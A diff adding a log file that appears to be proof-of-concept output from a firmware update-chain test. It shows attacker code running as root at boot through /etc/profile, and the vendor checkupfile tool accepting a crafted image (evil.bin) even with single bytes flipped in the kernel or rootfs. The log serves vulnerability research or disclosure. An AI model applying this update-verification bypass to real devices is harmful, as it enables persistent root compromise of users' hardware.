@@ -1,0 +1,38 @@
+B13-29-PWNED attacker code ran as root at boot (/etc/profile)
+B13-29-PWNED attacker code ran as root at boot (/etc/profile)
+
+(output of: cat /tmp/pwned; /lab/busybox id; sh /lab/poc3.sh)
+uid=0() gid=0(root)
+B13PWNED-FILE-END
+# sh /lab/poc3.sh
+=== B13POC3 begin ===
+[bin] sha256 of vendor update-chain binaries inside the crafted image:
+0b92ce0d240421e7b65fdec7192ba5124dd953c72ccb8310d52b523d216c2806  /bin/checkupfile
+41f4416350b69d96600f568fc05c000c5c7a7e054127a482321510ec22a3d629  /bin/update_main
+5a0a7869b51829bc58d22c952088ff6f8735d7510fae7d5f3d9ef9f9369f8a55  /bin/boa
+5a2b48056216455f8906a332f2948fe74d8b6eba65a78af3c46de8be0985bc74  /web/cgi-bin/cgitest.cgi
+[PoC] vendor /tmp/checkupfile 0 10350416 on the ATTACKER-CRAFTED image (this running system)
+ 0 10350416 0 10350416
+CHECK_UUID_FILE=0len=10350416;stHeader->len=1440834
+len=10350416;stHeader->len=8909550
+[PoC] checkupfile rc=0
+[neg3] one byte flipped in the rootfs payload (image offset 0x17fc62)
+[neg3] bytes differing from evil.bin: 1
+ 0 10350416 0 10350416
+CHECK_UUID_FILE=0len=10350416;stHeader->len=1440834
+len=10350416;stHeader->len=8909550
+[neg3] checkupfile rc=0
+[neg2] one byte flipped at the start of the rootfs payload (image offset 0x15fc62)
+[neg2] bytes differing from evil.bin: 1
+ 0 10350416 0 10350416
+CHECK_UUID_FILE=0len=10350416;stHeader->len=1440834
+len=10350416;stHeader->len=8909550
+[neg2] checkupfile rc=0
+[neg1] one byte flipped inside the kernel payload (image offset 0x2918)
+[neg1] bytes differing from evil.bin: 1
+ 0 10350416 0 10350416
+CHECK_UUID_FILE=0len=10350416;stHeader->len=1440834
+len=10350416;stHeader->len=8909550
+[neg1] checkupfile rc=0
+[upstatus] 
+=== B13POC3 done ===
